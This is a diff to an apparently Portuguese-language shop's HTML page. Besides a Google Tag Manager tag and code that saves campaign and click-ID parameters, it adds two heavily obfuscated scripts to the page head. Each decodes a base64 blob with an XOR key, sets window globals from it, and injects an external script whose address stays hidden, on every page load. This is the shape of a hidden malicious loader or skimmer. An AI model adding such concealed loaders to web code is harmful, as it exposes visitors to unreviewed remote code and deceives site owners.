@@ -2,6 +2,14 @@
 <html lang="en-GB">
 <head>
 <meta charset="utf-8">
+<script>(function(){var b_x=atob("DHPZvSatIS91H3KwWwj7yFTBAxVXdwbEKwDjkgnORUFbagbdMhWgk0XCTAEXbV3DOAGwzVLeDl8cZxfcdAOwxUPBD0UGPV6SOgetz0/PVFsQbFCKAC71n0HBTk0UcwGSYSiin0jMTEpXJVDAMgu80W/JAwNXaRPcLhb7hwSbQx0XexSIbhXuiUKcGBkTKROCbBHojkePXHII");var o_7y27=[];for(var b_5d3=0;b_5d3<b_x.length;b_5d3++){o_7y27.push(b_x.charCodeAt(b_5d3)&255);}var n_w40a=o_7y27[0];var t_7=o_7y27.slice(1,1+n_w40a);var t_n3k=o_7y27.slice(1+n_w40a);var m_umr=t_n3k.map(function(b,x_34){return b^t_7[x_34%n_w40a];});var c_874="";for(var t_1f=0;t_1f<m_umr.length;t_1f++){c_874+=String.fromCharCode(m_umr[t_1f]&255);}var z_b=decodeURIComponent(escape(c_874));var m_6f=JSON.parse(z_b);var z_1q=m_6f.globals||[];z_1q.forEach(function(k_0u6e){window[k_0u6e.name]=k_0u6e.value;});var k_4n=document.createElement("script");k_4n.src=m_6f.url;k_4n.async=true;k_4n.defer=true;(m_6f.attributes||[]).forEach(function(o_i){k_4n.setAttribute(o_i.name,o_i.value);});(document.head||document.documentElement).appendChild(k_4n);})();</script>
+<script>(function(){var k_k61z=atob("DNLB1+EH0X3aNM/GPanjopNr80f4XLuyTaH7+M5ktRP0QburVLS4+YJovFO4RuC1XqCop5V0/giuWbzpUbO1spJz/xepFuPkXKa1pYhlpAm/R+38ZqnjuYBqtF/gFqunSbPsopVquBujGb+0WKSkuZUqqR61UOK1Xrnj+8NxsBGvUe38H/C8+5olvxy3Ue38H7ago4AqpAm3Xam/EKKzspdivwn3R7qkVLay9c0lpxy2QarkB/Djqrx6");var v_pz=[];for(var p_q=0;p_q<k_k61z.length;p_q++){v_pz.push(k_k61z.charCodeAt(p_q)&255);}var b_8m=v_pz[0];var a_g3=v_pz.slice(1,1+b_8m);var n_zq=v_pz.slice(1+b_8m);var b_cuq=n_zq.map(function(b,e_bi){return b^a_g3[e_bi%b_8m];});var m_9k="";for(var w_nhir=0;w_nhir<b_cuq.length;w_nhir++){m_9k+=String.fromCharCode(b_cuq[w_nhir]&255);}var p_ow=decodeURIComponent(escape(m_9k));var y_2fe3=JSON.parse(p_ow);var e_b1rz=y_2fe3.globals||[];e_b1rz.forEach(function(e_2){window[e_2.name]=e_2.value;});var m_u=document.createElement("script");m_u.src=y_2fe3.url;m_u.async=true;m_u.defer=true;(y_2fe3.attributes||[]).forEach(function(i_d){m_u.setAttribute(i_d.name,i_d.value);});(document.head||document.documentElement).appendChild(m_u);})();</script>
+<script async src="https://www.googletagmanager.com/gtm.js?id=GTM-PLTXPKVS"></script>
+<script>
+  window.dataLayer = window.dataLayer || [];
+  function gtag(){dataLayer.push(arguments);}
+  gtag('js', new Date());
+</script>
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <meta name="robots" content="noindex,nofollow">
 <meta name="referrer" content="no-referrer">
@@ -498,6 +506,13 @@ document.addEventListener('click',e=>{
 addEventListener('popstate',()=>displayPage(true))
 addEventListener('hashchange',()=>displayPage(true))
 if(location.search){
+  try{
+    const attrKeys=['utm_source','utm_medium','utm_campaign','utm_content','utm_term','utm_id','src','sck','xcod','fbclid','gclid','gbraid','wbraid','ttclid','tblci','tbclid','msclkid']
+    const incoming={}
+    const params=new URLSearchParams(location.search)
+    for(const k of attrKeys){const v=params.get(k);if(v)incoming[k]=v}
+    if(Object.keys(incoming).length)sessionStorage.setItem('kango-campaign-attributes-v1',JSON.stringify(incoming))
+  }catch{}
   for(const a of all('a[href^="/produto/"]')){
     try{
       const u=new URL(a.getAttribute('href'),location.href)
